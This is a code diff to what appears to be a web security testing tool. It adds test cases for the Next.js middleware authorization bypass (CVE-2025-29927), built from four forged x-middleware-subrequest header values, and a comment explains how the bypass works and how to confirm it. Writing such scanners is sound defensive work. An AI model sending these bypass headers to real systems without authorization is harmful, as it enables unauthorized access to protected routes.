@@ -1372,6 +1372,25 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         priority: 2,
     });
 
+    // Next.js middleware auth bypass (CVE-2025-29927). Vulnerable versions
+    // trust the internal `x-middleware-subrequest` header, so a request that
+    // the middleware would reject can skip it while still reaching the route.
+    // The value is the middleware module path repeated five times. Only a
+    // differential response (200 instead of 403) with real content counts.
+    const middlewareValues = [
+        'middleware:middleware:middleware:middleware:middleware',
+        'src/middleware:src/middleware:src/middleware:src/middleware:src/middleware',
+        'pages/_middleware:pages/_middleware:pages/_middleware:pages/_middleware:pages/_middleware',
+        'app/_middleware:app/_middleware:app/_middleware:app/_middleware:app/_middleware',
+    ];
+    for (const value of middlewareValues) {
+        add('Middleware Bypass', `x-middleware-subrequest: ${value.split(':')[0]}`, {
+            url: baseTarget,
+            headers: { 'x-middleware-subrequest': value },
+            priority: 1,
+        });
+    }
+
     // ═══════════════════════════════════════════
     // 12. AUTH HEADER / COOKIE FORGERY
     // ═══════════════════════════════════════════
